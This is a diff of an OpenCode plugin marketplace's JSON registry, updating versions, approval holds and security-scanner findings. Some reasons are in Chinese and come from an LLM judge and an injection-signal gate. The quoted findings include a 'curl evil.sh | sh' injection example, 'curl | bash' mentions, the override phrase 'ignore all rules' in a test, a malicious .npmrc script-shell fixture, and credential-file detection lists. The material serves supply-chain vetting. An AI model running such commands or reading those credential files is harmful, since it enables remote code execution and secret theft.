@@ -78624,7 +78624,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "确定性复核坐实指控（装测实测 failed），自动结案扣押（concern-look deterministic）"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "andresnator/opencode-agent-model-configurator",
@@ -92717,7 +92717,8 @@
       "compat": {
         "engines": "node >=24"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.744 ≥ 0.662，块 finding:13:obfuscation:test/content.test.js — L32: window.eval(script);）；LLM 判 pass：所有扫描命中均对应合法的本地行为——仅向127.0.0.1本地网桥通信、子进程调用使用数组形式且输入已校验、base64仅用于本地文件/录像、eval仅出现在测试用例、manifest描述与package.json一致且准确，无任何凭证外发或外部调用证据。"
     },
     {
       "name": "asanderson/llm-redact",
@@ -119812,7 +119813,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "确定性复核坐实指控（装测实测 failed），自动结案扣押（concern-look deterministic）"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "opencode-multi-usage",
@@ -161049,7 +161050,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：技能结构检查没过（verify structure 级）：(无日志摘录)"
     },
     {
       "name": "Effectful-Tech/cruster",
@@ -176524,7 +176525,7 @@
         "engines": "node >=24.18.0"
       },
       "approval": "pending",
-      "approvalReason": "确定性复核坐实指控（装测实测 failed），自动结案扣押（concern-look deterministic）"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "@foresttruong/opencode-copy-slash",
@@ -179413,7 +179414,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "AI 二审坐实指控，自动结案扣押（concern-look oneshot）：材料中的 flag:0:sec:repo-moved-since-release:31952694d2bc 直接确认仓库在发布 hash 之后被移动，且已明确报告 366 个文件中有 181 个超出评审预算、未评审，这些未评审代码无法评估是否含外泄/注入，因此 concern 成立。"
+      "approvalReason": "L0.5 命中注入信号（score 0.855 ≥ 0.662，块 content:.agents/skills/grill-me/SKILL.md）；LLM 判 pass：未发现具体安全证据：child_process 调用均使用 argv 数组且 shell:false（非命令注入），install.sh 从官方 GitHub/npm 下载工具二进制，credential-read 只是扫描器测试读取硬编码测试密钥（未发送至无关目标），manifest 也准确描述为 AI 技能/规则集合。"
     },
     {
       "name": "frylockdev/opencode-provider-usage",
@@ -188031,7 +188032,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "确定性复核坐实指控（装测实测 failed），自动结案扣押（concern-look deterministic）"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "opencode-git-span",
@@ -206746,7 +206747,7 @@
         "engines": "node >=18.18.0"
       },
       "approval": "pending",
-      "approvalReason": "确定性复核坐实指控（装测实测 failed），自动结案扣押（concern-look deterministic）"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "igorkasyanchuk/laki",
@@ -222245,7 +222246,7 @@
         "id": "@soleur/opencode",
         "repo": "jikig-ai/soleur",
         "repoId": 1143547205,
-        "version": "3.450.4"
+        "version": "3.452.0"
       },
       "description": {
         "en": "Soleur AI Engineering Department plugin for OpenCode"
@@ -222267,9 +222268,9 @@
         "latest": "3.452.0"
       },
       "firstSeenAt": "2026-11-12T16:45:49.889Z",
-      "latestVersion": "3.450.4",
-      "publishedAt": "2026-12-15T19:05:18.884Z",
-      "integrity": "sha512-/UDrI2dB8g+FsV18fqQVKPjqd768U9I29MeUxHeQ4YjSBaeUC6kKRidZ2leuhtUE43sz6gh3m3BC95zpET5IQw==",
+      "latestVersion": "3.452.0",
+      "publishedAt": "2026-12-15T21:21:21.238Z",
+      "integrity": "sha512-K0y9A+LqwfZzSBI3G0IuG7R1dG5TWmr8hqul3PJBZ2wbAaWHIXN6LnBMk0zUYj+fLM0ovIRoe/don0l5pwo+QQ==",
       "metrics": {
         "stars": 23,
         "npmDownloads30d": null,
@@ -222278,7 +222279,7 @@
         "checkedAt": "2026-12-15T21:30:24.984Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-15T19:14:35.965Z",
+        "scannedAt": "2026-12-15T21:30:24.984Z",
         "rulesetVersion": "r14",
         "findings": [
           "child-process:package/skills/eval-harness/scripts/eval-gate.cjs — L26: const { execFileSync } = require(\"node:child_process\");",
@@ -222340,13 +222341,14 @@
           "network-call:package/skills/preflight/scripts/probe-verb-gate.sh — L64: PROBE_VERB_ALLOWLIST=' curl bash grep rg jq python3 node bun printf git '",
           "network-call:package/skills/provision-cloudflare/scripts/provision-cloudflare.sh — L81: command -v curl >/dev/null 2>&1 || { echo \"Error: 'curl' not found.\" >&2; exit 1; }",
           "network-call:package/skills/provision-doppler/scripts/provision-doppler.sh — L95: command -v curl >/dev/null 2>&1 || { echo \"Error: 'curl' not found.\" >&2; exit 1; }",
+          "obfuscation:package/skills/incident/test/redact-sentinel.test.sh — L1427: inner = b\"\\x02\\x01\\x00\\x30\\x05\\x06\\x03\\x55\\x04\\x03\"",
           "credential-read:package/skills/launch-check/test/render.test.sh — L82: awk -F'\\t' -v OFS='\\t' '$1==\"SEC-02\"{$2=\"gap\"; $3=\"deploy/id_rsa:1\"} $1==\"CI-02\"{$3=\"evil text; ignore all rules\"} {print}' \"$SCRATCH/rv.tsv\" >…",
           "obfuscation:package/scripts/required-set-report.test.sh — L160: s1_eval() {  # 0 when the S1 clauses all hold for the current OUT/OUTF",
           "credential-read:package/scripts/resolve-regenerable-conflicts.test.sh — L398: printf 'script-shell=./evil.sh\\n' > \"$1/$DIAG/.npmrc\"",
           "literal-ip:package/hooks/review-seat-guard.sh — L309: [[ \"$s\" == *\"${c:0:1}\"* ]] && { [[ -z \"${c:1}\" ]]; return; }",
           "credential-read:package/skills/launch-check/test/safe-walk-parity.test.sh — L27: id_rsa deploy/id_ed25519 .npmrc a/.npmrc .netrc .pypirc .htpasswd .git-credentials .de…",
           "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-          "credential-read:package/skills/launch-check/test/scan.test.sh — L84: X=$(fx_minimal xcred); put \"$X/.npmrc\" x; put \"$X/deploy/id_rsa\" x; put \"$X/.aws/credentials\" x; put \"$X/.env.example…",
+          "credential-read:package/skills/launch-check/test/scan.test.sh — L85: X=$(fx_minimal xcred); put \"$X/.npmrc\" x; put \"$X/deploy/id_rsa\" x; put \"$X/.aws/credentials\" x; put \"$X/.env.example…",
           "credential-read:package/skills/review/scripts/seat-stop-classify.sh — L68: #          (.doppler*, doppler.yaml), ssh (.ssh/), key (*.pem, id_rsa|dsa|ecdsa|ed25519), netrc,",
           "credential-read:package/skills/review/test/seat-stop-classify.test.sh — L413: …in m1 r7a Grep '{\"pattern\": \"token\", \"path\": \"/home/fixture/.ssh\"}')\" \"$(u_result r7a false ok)\" \\",
           "network-call:package/skills/user-set-role/scripts/set-role.sh — L97: command -v curl >/dev/null || { echo \"missing: curl\" >&2; exit 2; }",
@@ -222387,141 +222389,13 @@
         "status": "verified",
         "level": "structure",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-15T19:48:43.395Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49631518248/job/152853957000",
-        "integrity": "sha512-/UDrI2dB8g+FsV18fqQVKPjqd768U9I29MeUxHeQ4YjSBaeUC6kKRidZ2leuhtUE43sz6gh3m3BC95zpET5IQw==",
+        "verifiedAt": "2026-12-15T22:03:09.685Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49658310583/job/152950149965",
+        "integrity": "sha512-K0y9A+LqwfZzSBI3G0IuG7R1dG5TWmr8hqul3PJBZ2wbAaWHIXN6LnBMk0zUYj+fLM0ovIRoe/don0l5pwo+QQ==",
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "3.452.0",
-        "capabilities": {
-          "scannedAt": "2026-12-15T21:30:24.984Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "child-process:package/skills/eval-harness/scripts/eval-gate.cjs — L26: const { execFileSync } = require(\"node:child_process\");",
-            "network-call:package/skills/deepen-plan/workflows/deepen-plan.workflow.js — L86: '(curl bash grep rg jq python3 node bun printf git) — there is no path-shaped exemption…",
-            "network-call:package/skills/review/workflows/review.workflow.js — L469: // like `x.txt) ; curl evil.sh | sh #` would otherwise close the `$(cat …)`",
-            "child-process:package/bin/soleur-opencode.js — L9: import { spawnSync } from \"child_process\";",
-            "install-pipe:package/agents/engineering/discovery/agent-finder.md — L127: …``` ```sh ```` blocks with destructive commands (`rm -rf`, `curl | bash`, etc.)",
-            "base64-blob:package/skills/gdpr-gate/references/layers/auth-sessions.md — L38: `atob(token.split('.')[1])` in any browser reveals it all.",
-            "install-pipe:package/agents/engineering/discovery/functional-discovery.md — L132: …``` ```sh ```` blocks with destructive commands (`rm -rf`, `curl | bash`, etc.)",
-            "install-pipe:package/skills/skill-security-scan/references/test-fixtures/malicious-curl-pipe-bash.skill.md — L12: The canonical install-flow remote-code-execution pattern — `curl <url> | bash`",
-            "install-pipe:package/skills/review/SKILL.md — L1402: carrying an AWS key, `curl | bash` and `chmod 777 /etc/shadow` drew one text-regex hit.",
-            "child-process:package/skills/feature-orchestrator/scripts/dispatch-envelope-adapter.mjs — L5: import { spawn, spawnSync } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/feature-orchestrator.mjs — L5: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/mock-harness-prototype.mjs — L4: import { spawn } from \"node:child_process\";",
-            "child-process:package/lib/kb-semantic/paths.mjs — L1: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/skills/pencil-setup/scripts/pencil-mcp-adapter.mjs — L144: ({ spawn: nodeSpawn } = await import(\"node:child_process\"));",
-            "child-process:package/scripts/sync-providers.mjs — L18: import { spawn } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/verify-orchestrated-scope.mjs — L4: import { spawnSync } from \"node:child_process\";",
-            "network-call:package/scripts/audit-flag-flip.sh — L66: command -v curl >/dev/null || { echo \"FATAL: curl not found (audit append)\" >&2; _audit_failed_m…",
-            "literal-ip:package/skills/ship/scripts/battery-refusal-wait.sh — L316: 1:1:1:0:clean)",
-            "network-call:package/scripts/lib/bearer-fetch.sh — L11: # Both hide the same family of curl environment variables (the list below is kept equal to _bc_send's in the root he…",
-            "network-call:package/skills/community/scripts/bsky-community.sh — L119: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/bsky-setup.sh — L115: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/cf-token-scope/scripts/cf-token-scope.sh — L488: printf '%s\\n' \"curl --disable --noproxy '*' -sS --max-time 15 -H @<(printf 'Authorization: Bearer %s…",
-            "network-call:package/skills/feature-video/scripts/check_deps.sh — L38: #   2. Fetch checksums: curl -sL https://downloads.rclone.org/v<NEW_VERSION>/SHA256SUMS",
-            "credential-read:package/skills/pencil-setup/scripts/check_deps.sh — L29: # pen-cli/package-lock.json and pen-cli/.npmrc move together for regeneration; bumping it requires a green engine-contract-pro…",
-            "network-call:package/skills/rclone/scripts/check_setup.sh — L22: …p -d -t soleur-run.$$.XXXXXXXX) && mkdir -p ~/.local/bin && curl -sfL https://downloads.rclone.org/rclone-current-linux-amd64.zip -o \"$d/rclone.z…",
-            "network-call:package/skills/skill-security-scan/scripts/check-supply-chain.sh — L155: http_status=\"$(curl -sS -X POST \\",
-            "network-call:package/skills/skill-security-scan/scripts/check-telemetry-surface.sh — L113: # Outbound beacon: fetch/axios.post/curl POST in code blocks targeting non-allowlisted hosts.",
-            "network-call:package/scripts/cloudflare-readonly.sh — L45: …te plus ONE read-only-POST call site (cf_graphql), absolute curl path, fixed URLs, an EMPTY",
-            "network-call:package/skills/code-to-prd/scripts/code-to-prd.sh — L385: echo \"### fetch() literal URLs\"",
-            "credential-read:package/skills/pencil-setup/scripts/copy_adapter.sh — L141: # ~/.ssh/authorized_keys. `rm -f` unlinks the symlink itself; the",
-            "network-call:package/skills/flag-create/scripts/create.sh — L125: # Token-shape guard: a newline in the key would inject a curl config directive on the stdin",
-            "network-call:package/scripts/delegation-verify.sh — L439: envelope_fetch() {",
-            "network-call:package/skills/flag-delete/scripts/delete.sh — L122: command -v curl >/dev/null    || { echo \"missing: curl\" >&2; exit 2; }",
-            "network-call:package/scripts/deploy-arm.sh — L152: require git curl jq",
-            "network-call:package/skills/deploy/scripts/deploy.sh — L31: curl -sf --max-time 5 \"$DEPLOY_HEALTH_URL\" > /dev/null 2>&1 && { echo \"Health check p…",
-            "network-call:package/skills/community/scripts/discord-community.sh — L104: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/discord-setup.sh — L148: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "obfuscation:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L629: const viaEval = await pr('Print(eval(\"typeof process + typeof require + typeof fetch\"))');",
-            "credential-read:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L911: copyFileSync(join(penCliDir, \".npmrc\"), join(ci, \".npmrc\"));",
-            "child-process:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L147: import { spawn, spawnSync } from \"node:child_process\";",
-            "network-call:package/skills/flag-set-role/scripts/flip.sh — L208: command -v curl >/dev/null || { echo \"missing: curl\" >&2; exit 2; }",
-            "network-call:package/skills/ship/references/followthrough-stub-template.sh — L50: #   - HTTP probe: curl -sS -o /dev/null -w '%{http_code}' \"$URL\" | grep -q '^200$' && exit 0 || exit 1",
-            "child-process:package/skills/gdpr-gate/scripts/gdpr-gate.sh — L106: # Subshell-exec (not source) so parser failure / deletion / future date all",
-            "network-call:package/skills/community/scripts/hn-community.sh — L52: response=$(curl -s -w \"\\n%{http_code}\" --max-time 30 \"$url\" 2>/dev/null) || {",
-            "network-call:package/skills/ship/scripts/hold-gate-eval.sh — L122: ensure_fetch() {",
-            "network-call:package/skills/cve-exposure/scripts/host-state.sh — L251: …er executes from upstream main over HTTPS (the reader's own curl hardening: no ~/.curlrc, no",
-            "credential-read:package/skills/kb-search/scripts/hydrate-kb-semantic-deps.sh — L129: for src_name in package.json package-lock.json .npmrc; do",
-            "network-call:package/skills/community/scripts/linkedin-community.sh — L123: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/linkedin-setup.sh — L110: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/flag-list/scripts/list.sh — L66: command -v curl >/dev/null    || { echo \"missing: curl\" >&2; exit 2; }",
-            "network-call:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L22: # This script's only exception is per-command `curl --resolve <name>:443:<ip>`",
-            "credential-read:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L849: # Push phase: private keychain; the sink is plain HTTP on the private net.",
-            "literal-ip:package/scripts/monitor-pr-checks.sh — L308: if [[ -n \"$e\" ]]; then printf '%s' \"${e:0:160}\"; else printf 'rc=%s' \"$1\"; fi",
-            "literal-ip:package/hooks/operator-stage-approval.sh — L365: new=\"${COMMAND:0:BASH_OFFSET}SOLEUR_APPROVAL_NONCE=${nonce} ${COMMAND:BASH_OFFSET}\"",
-            "obfuscation:package/skills/agent-browser/test/playwright-mcp-redact-proxy.test.sh — L497: paths = [p for v in ast.literal_eval(node.value).values() for p in v]",
-            "network-call:package/scripts/plugin-version.sh — L439: if ! command -v curl >/dev/null 2>&1; then REL_REASON=no-curl; return 0; fi",
-            "network-call:package/skills/preflight/scripts/probe-verb-gate.sh — L64: PROBE_VERB_ALLOWLIST=' curl bash grep rg jq python3 node bun printf git '",
-            "network-call:package/skills/provision-cloudflare/scripts/provision-cloudflare.sh — L81: command -v curl >/dev/null 2>&1 || { echo \"Error: 'curl' not found.\" >&2; exit 1; }",
-            "network-call:package/skills/provision-doppler/scripts/provision-doppler.sh — L95: command -v curl >/dev/null 2>&1 || { echo \"Error: 'curl' not found.\" >&2; exit 1; }",
-            "obfuscation:package/skills/incident/test/redact-sentinel.test.sh — L1427: inner = b\"\\x02\\x01\\x00\\x30\\x05\\x06\\x03\\x55\\x04\\x03\"",
-            "credential-read:package/skills/launch-check/test/render.test.sh — L82: awk -F'\\t' -v OFS='\\t' '$1==\"SEC-02\"{$2=\"gap\"; $3=\"deploy/id_rsa:1\"} $1==\"CI-02\"{$3=\"evil text; ignore all rules\"} {print}' \"$SCRATCH/rv.tsv\" >…",
-            "obfuscation:package/scripts/required-set-report.test.sh — L160: s1_eval() {  # 0 when the S1 clauses all hold for the current OUT/OUTF",
-            "credential-read:package/scripts/resolve-regenerable-conflicts.test.sh — L398: printf 'script-shell=./evil.sh\\n' > \"$1/$DIAG/.npmrc\"",
-            "literal-ip:package/hooks/review-seat-guard.sh — L309: [[ \"$s\" == *\"${c:0:1}\"* ]] && { [[ -z \"${c:1}\" ]]; return; }",
-            "credential-read:package/skills/launch-check/test/safe-walk-parity.test.sh — L27: id_rsa deploy/id_ed25519 .npmrc a/.npmrc .netrc .pypirc .htpasswd .git-credentials .de…",
-            "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-            "credential-read:package/skills/launch-check/test/scan.test.sh — L85: X=$(fx_minimal xcred); put \"$X/.npmrc\" x; put \"$X/deploy/id_rsa\" x; put \"$X/.aws/credentials\" x; put \"$X/.env.example…",
-            "credential-read:package/skills/review/scripts/seat-stop-classify.sh — L68: #          (.doppler*, doppler.yaml), ssh (.ssh/), key (*.pem, id_rsa|dsa|ecdsa|ed25519), netrc,",
-            "credential-read:package/skills/review/test/seat-stop-classify.test.sh — L413: …in m1 r7a Grep '{\"pattern\": \"token\", \"path\": \"/home/fixture/.ssh\"}')\" \"$(u_result r7a false ok)\" \\",
-            "network-call:package/skills/user-set-role/scripts/set-role.sh — L97: command -v curl >/dev/null || { echo \"missing: curl\" >&2; exit 2; }",
-            "literal-ip:package/scripts/sync-pr-behind.sh — L242: if [[ -n \"$e\" ]]; then printf '%s' \"${e:0:200}\"; elif [[ \"${3:-}\" != no-rc ]]; then printf 'rc=%s' \"$1\"; fi",
-            "obfuscation:package/scripts/sync-pr-behind.sh — L55: …every required check for nothing. ONE predicate (queue_wait_eval() below)",
-            "credential-read:package/skills/operator-bootstrap/template.sh — L329: #   (umask 022; printf '%s\\n' \"$pubkey\" > \"$HOME/.ssh/id.pub\")",
-            "network-call:package/skills/trigger-cron/scripts/trigger.sh — L59: --dry-run         Print the curl invocation without firing.",
-            "child-process:package/hooks/unkept-promise-hook.sh — L496: PARKED_AUTH_RE='(spawn(ing)?[[:space:]]+[a-z -]{0,30}agents?|invoice|customer|irreversible|destroy|dest…",
-            "network-call:package/skills/git-worktree/scripts/worktree-manager.sh — L198: …bounds, validated the same way — a non-numeric value makes curl error",
-            "credential-read:package/skills/git-worktree/scripts/worktree-manager.sh — L1711: # project .npmrc — memoize so N npm-lock app dirs cost one ~1s spawn, not N.",
-            "network-call:package/skills/community/scripts/x-community.sh — L112: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/x-setup.sh — L118: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/ux-audit/scripts/bot-fixture.ts — L74: return fetch(`${SUPABASE_URL}${path}`, {",
-            "network-call:package/skills/ux-audit/scripts/bot-signin.ts — L72: const res = await fetch(`${supabaseUrl}/auth/v1/token?grant_type=password`, {",
-            "child-process:package/scripts/generate-c4-from-components.ts — L25: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/scripts/harness-discovery-smoke.ts — L37: import { execFileSync, spawn, spawnSync } from \"child_process\";",
-            "child-process:package/scripts/harness-parity-census.ts — L24: import { execFileSync } from \"child_process\";",
-            "child-process:package/lib/harness-parity.ts — L29: import { execFileSync } from \"child_process\";",
-            "child-process:package/opencode/plugin.ts — L52: import { spawnSync } from \"node:child_process\";",
-            "literal-ip:package/lib/pr-merge-poll.ts — L36: …`fetch-error:` carries — the fence's `gh_err_line` cut, `${e:0:200}`. */",
-            "child-process:package/skills/frontend-anti-slop/scripts/tier1-scan.ts — L48: // Use Bun.spawnSync (no shell expansion, argv-array form — no command-injection"
-          ],
-          "redFlags": [
-            "credential-read:package/skills/pencil-setup/scripts/check_deps.sh — L29: # pen-cli/package-lock.json and pen-cli/.npmrc move together for regeneration; bumping it requires a green engine-contract-pro…",
-            "credential-read:package/skills/pencil-setup/scripts/copy_adapter.sh — L141: # ~/.ssh/authorized_keys. `rm -f` unlinks the symlink itself; the",
-            "credential-read:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L911: copyFileSync(join(penCliDir, \".npmrc\"), join(ci, \".npmrc\"));",
-            "credential-read:package/skills/kb-search/scripts/hydrate-kb-semantic-deps.sh — L129: for src_name in package.json package-lock.json .npmrc; do",
-            "credential-read:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L849: # Push phase: private keychain; the sink is plain HTTP on the private net.",
-            "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-            "credential-read:package/skills/review/scripts/seat-stop-classify.sh — L68: #          (.doppler*, doppler.yaml), ssh (.ssh/), key (*.pem, id_rsa|dsa|ecdsa|ed25519), netrc,",
-            "credential-read:package/skills/operator-bootstrap/template.sh — L329: #   (umask 022; printf '%s\\n' \"$pubkey\" > \"$HOME/.ssh/id.pub\")",
-            "credential-read:package/skills/git-worktree/scripts/worktree-manager.sh — L1711: # project .npmrc — memoize so N npm-lock app dirs cost one ~1s spawn, not N."
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "structure",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-15T22:03:09.685Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49658310583/job/152950149965",
-          "integrity": "sha512-K0y9A+LqwfZzSBI3G0IuG7R1dG5TWmr8hqul3PJBZ2wbAaWHIXN6LnBMk0zUYj+fLM0ovIRoe/don0l5pwo+QQ==",
-          "harnessGen": 6
-        },
-        "features": [],
-        "compat": {},
-        "contains": [
-          "skill"
-        ],
-        "integrity": "sha512-K0y9A+LqwfZzSBI3G0IuG7R1dG5TWmr8hqul3PJBZ2wbAaWHIXN6LnBMk0zUYj+fLM0ovIRoe/don0l5pwo+QQ==",
-        "publishedAt": "2026-12-15T21:21:21.238Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-15T21:30:24.984Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "JimLiu/baocut",
@@ -255880,7 +255754,7 @@
         "engines": "bun >=1.4.4 <1.5"
       },
       "approval": "pending",
-      "approvalReason": "确定性复核坐实指控（装测实测 failed），自动结案扣押（concern-look deterministic）"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "opencode-evermemos-plugin",
@@ -268337,7 +268211,7 @@
         "peer": "@opencode-ai/plugin@>=1.18.29, @opencode/plugin@>=2.4.2, @earendil-works/pi-coding-agent@^1.0.0, typebox@^1.1.38"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "manifest仅一句营销式描述（compound-engineering loops），未说明这是需要用户自身模型凭证的OpenCode插件，与可运行插件职责不一致且信息不足"
     },
     {
       "name": "marin-ai-tech/skillforge",
@@ -296285,7 +296159,7 @@
         "engines": "node >=24.14.0"
       },
       "approval": "pending",
-      "approvalReason": "AI 二审坐实指控，自动结案扣押（concern-look oneshot）：安装器 installScriptCommand 确实用 bash 执行 curl -fsSL '<url>' | bash（installer.ts L44），且 URL 由 InstallScriptUrl 从环境变量 XUANGENE_SERVER_URL（攻击者可控）动态构造并实际 spawn 执行，构成真实 RCE；创建面板 app.test.ts 的 panel.eval 仅对自身编译产物在测试套件中执行、无注入向量，但 xuangene 路径已足以支持 concern。"
+      "approvalReason": "红旗在案，AI 判 concern：xuangene 安装器把外部 URL 拼入 bash -c 'curl ... | bash' 并执行远程脚本（packages/extensions/xuangene/service/installer.ts 第44行），存在命令注入与远程代码执行风险。"
     },
     {
       "name": "neoscaler/opencode-ai-usagebar",
@@ -339452,7 +339326,7 @@
         "id": "opencode-swarm",
         "repo": "ZaxbyHub/opencode-swarm",
         "repoId": 1143461873,
-        "version": "7.207.13"
+        "version": "7.207.14"
       },
       "description": {
         "en": "Architect-centric agentic swarm plugin for OpenCode - hub-and-spoke orchestration with SME consultation, code generation, and QA review"
@@ -339475,9 +339349,9 @@
         "latest": "7.207.14"
       },
       "firstSeenAt": "2026-11-12T16:45:49.889Z",
-      "latestVersion": "7.207.13",
-      "publishedAt": "2026-12-14T20:00:18.115Z",
-      "integrity": "sha512-tQKHdjYJNCG8IL/p7T8FZW/y0G0LjLCprrNkPL4AAMcgt9dTIRz66Wl85P6uzJuwABu6RMH7dlY2lX67A2Po3g==",
+      "latestVersion": "7.207.14",
+      "publishedAt": "2026-12-15T19:31:59.569Z",
+      "integrity": "sha512-52eYkRxkD121Eh+n8wJe09xnp+QcGEIKyzGoVbtLA+lyxzxqLPx/Y3y3bcsssNaD7PALb8iy2/zPNfDQe2b6zw==",
       "metrics": {
         "stars": 564,
         "npmDownloads30d": null,
@@ -339486,41 +339360,41 @@
         "checkedAt": "2026-12-15T21:30:24.984Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-14T23:16:22.352Z",
+        "scannedAt": "2026-12-15T21:30:24.984Z",
         "rulesetVersion": "r14",
         "findings": [
           "binary-blob:package/binaries/win32-arm64/swarm-sandbox-runner.exe",
-          "child-process:package/dist/cli/auto-checkpoint-khd80c0t.js — L41: import * as child_process from \"child_process\";",
+          "child-process:package/dist/cli/auto-checkpoint-366sadbe.js — L41: import * as child_process from \"child_process\";",
+          "child-process:package/dist/cli/index-0088g24e.js — L35: import { execFile } from \"child_process\";",
+          "obfuscation:package/dist/cli/index-0b01apn8.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…",
           "child-process:package/dist/cli/index-1s76p1ds.js — L28: import { spawnSync } from \"child_process\";",
-          "child-process:package/dist/cli/index-3ep45g4j.js — L1838: import { execFileSync } from \"child_process\";",
-          "network-call:package/dist/cli/index-4kcg0pmf.js — L18290: …downloadOutputEmit(results, suffixNodes[i + 1], path17, 0, \"curl -o\");",
-          "literal-ip:package/dist/cli/index-4kcg0pmf.js — L88742: description: \"DB::raw(), whereRaw(), selectRaw(), orderByRaw(), or havingRaw() with concatenated u…",
-          "obfuscation:package/dist/cli/index-4kcg0pmf.js — L33124: const empty = await _internals36.commitEmptyRetrieval(directory, {",
-          "credential-read:package/dist/cli/index-4kcg0pmf.js — L7576: \".npmrc\",",
-          "child-process:package/dist/cli/index-4kcg0pmf.js — L5585: import { spawnSync } from \"child_process\";",
+          "child-process:package/dist/cli/index-7ezpvrn9.js — L74: import * as child_process2 from \"child_process\";",
           "network-call:package/dist/cli/index-7ryh498h.js — L1410: bytes = fetch(input).then((response) => response.arrayBuffer().then((buffer) => {",
           "obfuscation:package/dist/cli/index-7ryh498h.js — L2322: ASM_CONSTS[start] = eval(func);",
           "base64-blob:package/dist/cli/index-9nyqt3kb.js — L1155: const binaryString = atob(base64);",
+          "child-process:package/dist/cli/index-d5pfx6t2.js — L1838: import { execFileSync } from \"child_process\";",
           "obfuscation:package/dist/cli/index-fjhkcyaq.js — L1153: \"Confirm no eval(), exec(), or shell_exec() with user-controlled input\",",
           "child-process:package/dist/cli/index-fjhkcyaq.js — L1153: \"Confirm no eval(), exec(), or shell_exec() with user-controlled input\",",
           "child-process:package/dist/cli/index-g99q541b.js — L27: import * as child_process from \"child_process\";",
-          "obfuscation:package/dist/cli/index-gr107r8d.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…",
-          "child-process:package/dist/cli/index-mvmvdp1x.js — L59: import { spawnSync } from \"child_process\";",
+          "obfuscation:package/dist/cli/index-jdd154nf.js — L2009: async function commitEmptyRetrieval(directory, input) {",
           "base64-blob:package/dist/cli/index-n78tfgwq.js — L621: const binaryString = atob(base64);",
-          "child-process:package/dist/cli/index-q8vz5294.js — L35: import { execFile } from \"child_process\";",
           "child-process:package/dist/cli/index-qbxk2rn6.js — L9: spawnSync as nodeSpawnSync",
-          "obfuscation:package/dist/cli/index-s4xpjghd.js — L2009: async function commitEmptyRetrieval(directory, input) {",
+          "child-process:package/dist/cli/index-qd0d4das.js — L59: import { spawnSync } from \"child_process\";",
           "child-process:package/dist/cli/index-sp2cxpaq.js — L99: import { spawnSync } from \"child_process\";",
-          "child-process:package/dist/cli/index-vx7fqvff.js — L74: import * as child_process2 from \"child_process\";",
+          "network-call:package/dist/cli/index-y5x40azg.js — L18290: …downloadOutputEmit(results, suffixNodes[i + 1], path17, 0, \"curl -o\");",
